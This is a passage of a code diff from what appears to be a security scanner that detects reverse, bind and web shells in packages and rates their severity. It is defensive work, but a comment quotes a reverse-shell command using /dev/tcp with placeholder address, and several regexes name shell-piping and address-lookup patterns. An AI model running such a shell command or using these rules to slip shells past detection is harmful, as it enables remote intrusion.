+        given = next((data for data in _metered(_JS_DATA.finditer(code), meter, path, 1500) if _js_runs(data.group(1), code[data.end():data.end() + 1500])), None)
         if given is not None:
             caller = _JS_CALLER.search(code)
             if caller is None:
@@ -739,6 +1085,9 @@ def _javascript(text: str) -> Iterator[tuple[str, str, int]]:
         yield "web", "", web.start()
 
 
+_JS_JOINED = re.compile(r"\b(\w+)\s*\.\s*pipe\s*\(\s*[\w.]+\.stdin\b|\.(?:stdout|stderr)\s*\.\s*pipe\s*\(\s*(\w+)\b|stdio\s*:\s*\[\s*(\w+)\b")
+
+
 def _js_host(arguments: str, code: str) -> str:
     named = re.search(r"host(?:name)?\s*:\s*([^,}\s]+)", arguments[:200])
     if named is not None:
@@ -749,68 +1098,94 @@ def _js_host(arguments: str, code: str) -> str:
 
 # --- the package -----------------------------------------------------------------------------------------------------------------
 
-def _row(text: str, offset: int) -> int:
-    return text.count("\n", 0, offset)
-
-
 def _in_language(place: at.Place, lang: str, text: str, meter: Any) -> Iterator[tuple[str, str, int]]:
     if lang == "python":
         root = place.source.root if place.source is not None and place.lang == "python" else textparse.parse("python", text, place.path, meter)
         yield from _python(root)
-    elif lang == "javascript":
-        yield from ((kind, host, _row(text, offset)) for kind, host, offset in _javascript(text))
-    else:
-        yield from ((kind, host, _row(text, offset)) for kind, host, offset in _foreign(lang, text))
+        return
+    ends: list[int] | None = None
+    for kind, host, offset in _javascript(text, meter, place.path) if lang == "javascript" else _foreign(lang, text, meter, place.path):
+        if ends is None:
+            ends = [found.start() for found in re.finditer("\n", text)]
+        yield kind, host, bisect.bisect_left(ends, offset)
 
 
-def severity(kind: str, host: str, document: bool, testing: bool, text: str) -> str:
+_COMPUTED = re.compile(r"(?<!\w)(\w+)=[\"']?(?:\$\(|`)([^\n]{0,300})")
+# the machine's own address: a command that prints it, and filters that only pick from what they are given
+_OWN_ADDRESS = re.compile(r"\s*(?:hostname\s+-[iI]|ip\s+(?:-\w+\s+)*(?:a|addr|address)(?:\s+\w{1,15})*|ifconfig(?:\s+\w{1,15})?)\s*(?:2>\s*/dev/null\s*)?"
+                          r"(?:\|\s*(?:awk\s+(?:-F\s*\S{1,5}\s+)?'\s*(?:/[\w .\\]+/\s*)?\{\s*print\s+\$(?:\d+|NF|\(NF-\d\))\s*;?\s*(?:exit\s*)?\}'|(?:head|tail)(?:\s+-(?:n\s*)?\d+)?|cut(?:\s+-[dfc]\s*(?:'[^']{1,3}'|\"[^\"]{1,3}\"|[^\s|]{1,5}))+|"
+                          r"grep(?:\s+-[a-eg-zA-Z]+)*\s+(?:'[^'\n]*'|\"[^\"$`\n]*\"|[\w.]+)|tr\s+-d\s+(?:'[^']*'|\"[^\"]*\"|\S+))\s*)*[)`]")
+
+
+def _computed(text: str) -> dict[str, bool]:
+    """The names a command gives a value, and whether each such command only asks for an address of the machine itself."""
+    held: dict[str, bool] = {}
+    for name, rest in _COMPUTED.findall(text):
+        held[name] = held.get(name, True) and _OWN_ADDRESS.match(rest) is not None and all(at.address(literal) != at.REAL for literal in re.findall(r"\d+(?:\.\d+){3}", rest))
+    return held
+
+
+def severity(kind: str, host: str, document: bool, testing: bool, computed: Mapping[str, bool] = MappingProxyType({})) -> str:
     """Critical for a shell given to an address that is reachable, for one that waits for any caller, and for a web shell that lies
-    ready as a file; high for each of them in a skill that says it is about security testing, whose material quotes them, and for a
-    script that takes the address from elsewhere. A document that leaves the address to the reader is a lesson, low, unless
-    a variable holds it in a skill that is about something else. A shell to this machine itself is low."""
+    ready as a file; high for each of them in a skill whose name or description says it is about security testing, whose material
+    quotes them, but not for a program of its own that names a reachable host, and for a script that takes the address from
+    elsewhere. A method that has the name of a function that runs commands is low. A document that leaves the address to the reader is a lesson, low, unless a variable holds it in a skill that is about
+    something else. A shell to this machine itself is low. `computed` are the names a command gives a value: an address
+    that is looked up is as good as one that is written, but for the machine's own in a lesson."""
+    if kind in ("method", "methods"):
+        return "low"
     if kind == "reverse":
         kind_of = at.address(host)
         if kind_of == at.LOCAL:
             return "low"
-        if kind_of == at.OPEN and not re.search(rf"(?<!\w){re.escape(host.strip('${}'))}=[\"']?(?:\$\(|`)", text):
+        if kind_of == at.OPEN and (computed.get(host.strip("${}"), True) if document and testing else host.strip("${}") not in computed):
             return ("medium" if host.startswith("$") and not testing else "low") if document else "high"
     elif kind == "bind" and host and at.address(host) == at.LOCAL:
         return "low"
     elif document and (testing or kind == "web"):
         return "medium" if kind == "bind" or not testing else "low"
-    return "high" if testing else "critical"
+    return "high" if at.lesson(testing, host, document) else "critical"
 
 
 def hits(package: Package) -> Iterator[Hit]:
-    """Every shell given away, once for each line."""
-    seen: set[tuple[str, int]] = set()
-    testing = at.about_security_testing(package)
+    """Every shell given away, the most severe one of each line."""
+    yield from at.strongest(_all_hits(package))
+    for place in at.not_read(package):
+        yield Hit(place.path, place.first_line, "the names of this text are too many to follow: a command written with one behind this line may be missed", "unread", "", place.document, "low")
 
-    def new(path: str, line: int, text: str, kind: str, host: str, document: bool, whole: str = "") -> Iterator[Hit]:
-        if (path, line) not in seen:
-            seen.add((path, line))
-            yield Hit(path, line, text.strip(), kind, host, document, severity(kind, host, document, testing, whole))
+
+def _all_hits(package: Package) -> Iterator[Hit]:
+    testing = at.about_security_testing(package)
+    texts = {unit.path: unit.text for unit in package.text_files}
+    computed: dict[str, dict[str, bool]] = {}
+
+    def new(place: at.Place, line: int, text: str, kind: str, host: str) -> Hit:
+        if place.path not in computed:
+            computed[place.path] = _computed(texts.get(place.path, ""))
+        if kind == "method":
+            text = "a method of this name; what it runs is not shown: " + text.strip()
+        elif kind == "methods":
+            text = f"more than {_METHODS} lines of this file give a request to a method with the name of a function that runs commands: this one and those behind it are not listed"
+        return Hit(place.path, line, text, kind, host, place.document, severity(kind, host, place.document, testing, computed[place.path]))
 
     for step in at.all_steps(package):
-        place = step.place
         for kind, host in _shell_hits(step):
-            yield from new(place.path, step.line, step.text, kind, host, place.document, place.text)
+            yield new(step.place, step.line, step.text, kind, host)
         inline = _inline(step)
         if inline is not None and inline[1]:
-            for kind, host, _line in _in_language(at.Place(place.path, "bash", inline[1], step.line, place.document), inline[0], inline[1], package.meter):
-                yield from new(place.path, step.line, step.text, kind, host, place.document, place.text)
+            for kind, host, _offset in _foreign(*inline, package.meter, step.place.path):
+                yield new(step.place, step.line, step.text, kind, host)
         held = at.written_text(step)
         if held is not None and ("$_" in held or "<%" in held or "php://" in held):
-            for kind, host, _line in _foreign("aspx" if "<%" in held and "Request" in held else "jsp" if "<%" in held else "php", held):
-                yield from new(place.path, step.line, step.text, kind, host, place.document, place.text)
+            for kind, host, _offset in _foreign("aspx" if "<%" in held and "Request" in held else "jsp" if "<%" in held else "php", held, package.meter, step.place.path):
+                yield new(step.place, step.line, step.text, kind, host)
+    for place in at.programs(package):
+        for kind, host, row in _in_language(place, place.lang, place.text, package.meter):
+            yield new(place, place.line(row), place.shown(row), kind, host)
     for place in at.places(package):
-        if place.lang != "bash":
-            for kind, host, row in _in_language(place, place.lang, place.text, package.meter):
-                yield from new(place.path, place.line(row), place.shown(row), kind, host, place.document, place.text)
-            continue
         # a line whose grammar a placeholder or a broken quote ends (`bash -i >& /dev/tcp/<IP>/<PORT> 0>&1`)
-        if "/dev/tcp/" in place.text or "/dev/udp/" in place.text:
-            for row, line in enumerate(place.text.split("\n")):
-                found = _DEV_SHELL.search(line)
-                if found is not None and not _COMMENT.match(line):
-                    yield from new(place.path, place.line(row), line, "reverse", found.group(1), place.document)
+        if place.lang == "bash" and ("/dev/tcp/" in place.text or "/dev/udp/" in place.text):
+            for row, line in enumerate(place.rows):
+                if not _COMMENT.match(line):
+                    for found in itertools.islice(_DEV_SHELL.finditer(line), 50):
+                        yield new(place, place.line(row), line, "reverse", found.group(1))
